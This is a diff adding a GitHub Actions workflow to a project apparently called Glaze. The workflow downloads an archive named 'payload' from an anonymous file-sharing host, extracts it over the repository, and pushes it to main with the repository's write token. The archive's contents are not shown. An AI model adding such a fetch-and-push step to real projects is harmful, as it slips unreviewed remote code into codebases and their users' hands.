@@ -1,0 +1,30 @@
+name: Sync v160
+
+on: workflow_dispatch
+
+permissions:
+  contents: write
+
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: main
+          fetch-depth: 0
+      - name: Download payload
+        run: |
+          set -euo pipefail
+          curl -fsSL -H "Referer: https://qu.ax/gUHHy" -o /tmp/payload.tar.gz https://qu.ax/gUHHy.gz
+          echo "b9d1d9d7d661c49d5c43de869572d9357be0d5ca8857ef7ce01a224a9612c614  /tmp/payload.tar.gz" | sha256sum -c -
+          tar -xzf /tmp/payload.tar.gz
+          chmod +x scripts/bench_v160.sh scripts/check-docs.sh scripts/build-showcase.sh
+      - name: Commit and push
+        run: |
+          git config user.name "Glaze Release"
+          git config user.email "release@opencodepers.github.io"
+          git add -A
+          if git diff --cached --quiet; then echo "no changes"; exit 0; fi
+          git commit -m "Glaze v1.6.0: channels, 3D preview, presets and parity nodes"
+          git push https://x-access-token:${{ secrets.GITHUB_TOKEN }}@github.com/opencodepers/glaze.git HEAD:main
